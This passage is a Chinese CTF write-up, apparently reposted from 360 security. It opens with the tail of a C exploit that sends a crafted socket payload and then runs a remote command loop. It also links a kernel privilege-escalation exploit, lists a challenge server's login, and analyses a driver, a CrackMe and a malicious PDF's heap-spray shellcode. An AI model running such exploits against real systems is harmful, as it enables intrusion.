+&nbsp; &nbsp; data[81]=0x86;<br>
+&nbsp; &nbsp; data[82]=0x04;<br>
+&nbsp; &nbsp; data[83]=0x08;<br>
+&nbsp; &nbsp; data[88]=0xb3;<br>
+&nbsp; &nbsp; data[89]=0xb0;<br>
+&nbsp; &nbsp; data[90]=0x04;<br>
+&nbsp; &nbsp; data[91]=0x08;<br>
+&nbsp; &nbsp; write(sockfd, data, 92);<br>
+&nbsp; &nbsp; /* exchange data */<br>
+&nbsp; &nbsp; while(1)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;char command[100];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;char ch[1024];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;gets(command);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;command[strlen(command)]=10;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printf("%s\n", command);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;write(sockfd, command, strlen(command)+1);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;read(sockfd, ch, 1024);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printf("%s\n", ch);<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; /* close the socket */<br>
+&nbsp; &nbsp; close(sockfd);<br>
+&nbsp; &nbsp; return 0;<br>
+}</code></pre></div>特殊解法：<br>
+<br>
+我们看下服务器内核：<br>
+<br>
+Linux ip-172-31-4-186 3.13.0-39-generic #66-Ubuntu SMP Tue Oct 28 13:31:23 UTC 2014 i686 i686 i686 GNU/Linux<br>
+<br>
+Ubuntu 2014目测可以提权：直接上exp：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.exploit-db.com%2Fexploits%2F36746%2F" target="_blank">https://www.exploit-db.com/exploits/36746/</a><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120295157643beaedcc5a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120295157643beaedcc5a.png" class="size-full visible animated" width="397px"></a></div><br>
+直接获得flag<br>
+<br>
+第五题<br>
+<br>
+内核驱动提权<br>
+<br>
+提示：<br>
+<br>
+root用户有/dev/memdev0~3三个字符设备，用来从用户分配好的内存中存取用户数据。这些设备为root所有，root账户下保存着这个设备的key。<br>
+<br>
+服务器地址： 54.223.136.6<br>
+<br>
+帐号：ctf<br>
+<br>
+密码：ctf2015ctf<br>
+<br>
+逆向<br>
+<br>
+第一题<br>
+<br>
+给了一个32 位的有问题的驱动。<br>
+<br>
+很快定位到问题：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120299677e7c52ea2fc7f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120299677e7c52ea2fc7f.png" class="size-full visible animated" width="415px"></a></div><br>
+修补如下：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112030c289174cdb1ec404.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112030c289174cdb1ec404.png" class="size-full visible animated" width="364px"></a></div><br>
+这里修补还有2 个坑点：<br>
+<br>
+1. 驱动加载是会算校验和的，所以需要用loadpe 修改。（这点刚好知道）<br>
+<br>
+2. 这儿修补时，还需要修改此处代码对应的重定位表。<br>
+<br>
+分析unload 函数，发现需要p 不为0.<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112030c289174cdb1ec404.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112030c289174cdb1ec404.png" class="size-full visible animated" width="364px"></a></div><br>
+寻找对p 赋值的地方：在IRG_MJ_CREATE 的分派函数中。此外还需要满足请求进程的<br>
+<br>
+pid==360(这点很难办到，看了下对程序后面逻辑没有影响，直接patch 修改)。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112031435515f5354abbbf.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112031435515f5354abbbf.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112032ae49bd21fcfac7fd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112032ae49bd21fcfac7fd.png" class="size-full visible animated" width="372px"></a></div><br>
+另外，写了个代码触发执行IRG_MJ_CREATE：<div id="code6"><pre><code class="cpp">#include &lt;windows.h&gt;<br>
+#include &lt;stdio.h&gt;<br>
+#define PAGE_SIZE 0x1000<br>
+#define OBJ_CASE_INSENSITIVE 0x00000040<br>
+#define FILE_OPEN_IF 0x00000003<br>
+#define KERNEL_NAME_LENGTH 0x0D<br>
+//main 函数<br>
+int main()<br>
+{<br>
+HANDLE DeviceHandle=NULL;<br>
+ULONG ReturnLength = 0;<br>
+PVOID MappedBase=NULL;<br>
+ULONG DllCharacteristics = DONT_RESOLVE_DLL_REFERENCES;<br>
+ULONG ShellCodeSize = PAGE_SIZE;<br>
+char DeviceName[] = "\\\\.\\360Dst";<br>
+HANDLE handle = CreateFile(DeviceName, GENERIC_READ|GENERIC_WRITE,<br>
+FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);<br>
+if(handle == INVALID_HANDLE_VALUE)<br>
+{<br>
+&nbsp; &nbsp; printf("CreateFile error:%d\n", GetLastError());<br>
+&nbsp; &nbsp; }<br>
+else<br>
+{<br>
+&nbsp; &nbsp; printf("CreateFile succ\n");<br>
+}<br>
+return 0;<br>
+}</code></pre></div>接下来在unload 的对应函数返回处下断，查看那几块内存，成功获取flag<br>
+<br>
+第二题<br>
+<br>
+需要成功运行HTTPServer，通过分析HTTPServer或者其他方式获得Key。<br>
+<br>
+这是一个exe打包的python程序，可以按照<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fbbs.pediy.com%2Fshowthread.php%3Ft%3D111428" target="_blank">http://bbs.pediy.com/showthread.php?t=111428</a>中的方法提取出了bytecode并转换成了pyc文件，再用pycdc将pyc反编译得到python的源码，也可以unpy2exe，解压得到两个pyc。pyREtic反编译<br>
+<br>
+代码过长，这里就不贴了<br>
+<br>
+读 代码，发现首先判断httpheader里是否存在Range，用其中的一个数字调用了HelloWorld.dll中的函数，然后用返回值替换掉key 中的*，然后用作key使用aes解密。反编译dll，函数HelloWorld只返回三种值，全部尝试一次，得到key：<div id="code19"><pre><code>try:<br>
+if 'Range' in self.headers:<br>
+(s, e) = self.headers['Range'].strip().split('-', 1)<br>
+print "Got 'Range': ", s, ' to ', e, '...\n'<br>
+import ctypes as ctypes<br>
+lib = ctypes.CDLL('Helloworld.dll')<br>
+r = lib.HelloWorld(int(e) &amp; 0xFFFFFFFFL)<br>
+rkey = base64.b64decode(key).replace('*', str(r))<br>
+aes = pyaes.AESModeOfOperationCTR(rkey)<br>
+decrypted = aes.decrypt(base64.b64decode(ciphertext))<br>
+print 'key is ' + decrypted<br>
+else:<br>
+print 'key is dHJ5IGFnYWluIQ=='<br>
+except:<br>
+print 'key is ZXJyb3I='</code></pre></div>第三题<br>
+<br>
+CrackMe。用户名请使用CTF比赛平台注册的用户名。<br>
+<br>
+下载后发现是VC8的程序，无壳无花，直接用xspy定位按钮响应函数：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112034859fcf257b6ecd4c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112034859fcf257b6ecd4c.png" class="size-full visible animated" width="480px"></a></div><br>
+直接扔到OD，下个断点向下跟：<br>
+<br>
+第一个关键函数和跳转，貌似会检查你的用户名和下载的用户名知否一致？不一致就会挂，这里一致的话直接过掉。然后看到一串奇怪的base64:<br>
+<br>
+eax=00195EE0, (ASCII "5CjV18S5la+Q/rIrXkhMRQ==")<br>
+<br>
+ebx=D2993F27<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112037594da97397077104.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112037594da97397077104.png" class="size-full visible animated" width="480px"></a></div><br>
+继续往下找比较的地方（跳过很多求长度的循环）：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112037596614b328d4515a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112037596614b328d4515a.png" class="size-full visible animated" width="480px"></a></div><br>
+这里可以很容易看出是一个字符串的拼接，把输入的密码按照奇数和偶数位拆开，然后做拼接，继续前进……<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120386c2c48fd3f540cfe.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120386c2c48fd3f540cfe.png" class="size-full visible animated" width="480px"></a></div><br>
+看到了关键的比较函数，push了两个参数，一个是变换了之后的密码，还有一串乱七八糟的16进制，F7跟进去看看：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120380480c73f4418e6f0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120380480c73f4418e6f0.png" class="size-full visible animated" width="480px"></a></div><br>
+断点下到这里，一目了然。直接把变换后的密码和那串数字比较：<br>
+<br>
+3 5436a56313853356c612b512f724972586b684d52513d3d<br>
+<br>
+所以写个脚本，把变换之前的密码求出来，即拆成两半，然后插入……<br>
+<br>
+最后的flag:（每人的flag不同）<br>
+<br>
+325f473264a957623518368b5638345d65c2651123bd531d<br>
+<br>
+解法二：<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fblogs.360.cn%2Fblog%2Fcve_2015_6135_http_rce_analysis%2F" target="_blank">http://blogs.360.cn/blog/cve_2015_6135_http_rce_analysis/</a><br>
+<br>
+根绝Server输出的Range信息可以获得关键点<br>
+<br>
+通过触发Range的整数溢出来获得key<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120391b6f0b505597fbc5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120391b6f0b505597fbc5.png" class="size-full visible animated" width="480px"></a></div><br>
+第四题：<br>
+<br>
+分析提供的PDF文件<br>
+<br>
+解法一：<br>
+<br>
+下载pdf后，杀毒软件会报毒，用PDFStreamDumper打开，发现有一段javascrip脚本。用Format javascript - javascript UI，提示cve-2008-2992，我们下载一个小于8.1.2版本的adobe reader 打开pdf，成功弹出flag：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112039614d7902d28c2d18.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112039614d7902d28c2d18.png" class="size-full visible animated" width="264px"></a></div><br>
+解法二：<br>
+<br>
+一个pdf 文件，第一感觉和之前火眼的一个题目类似。用jsunpack-n 提取pdf 中的js 代<br>
+<br>
+码。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/150611204047c7bbb5c77d5645.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/150611204047c7bbb5c77d5645.png" class="size-full visible animated" width="480px"></a></div><br>
+变量替换之后，发现就是个堆喷。<br>
+<br>
+后面提取shellcode。提取出来后shellcode 反汇编如下：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112040e9bebd6df829c707.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112040e9bebd6df829c707.png" class="size-full visible animated" width="428px"></a></div><br>
+直接把shellcode转成c语言16进制字符串形式，编译，运行，直接出了flag：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112041e68730ef33a4e322.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112041e68730ef33a4e322.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+第五题<br>
+<br>
+参加<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fpurpleroc.com%2FMD%2FCrackme5.html" target="_blank">http://purpleroc.com/MD/Crackme5.html</a><br>
+<br>
+<br>
+本文由 360安全播报 原创发布，如需转载请注明来源及本文地址。<br>
+本文地址：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fbobao.360.cn%2Fctf%2Fdetail%2F138.html" target="_blank">http://bobao.360.cn/ctf/detail/138.html</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="CTF-articles.html">CTF交流</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6697.html"><span>Jiava</span></a><span class="posts">26篇文章</span><span class="posts">271篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
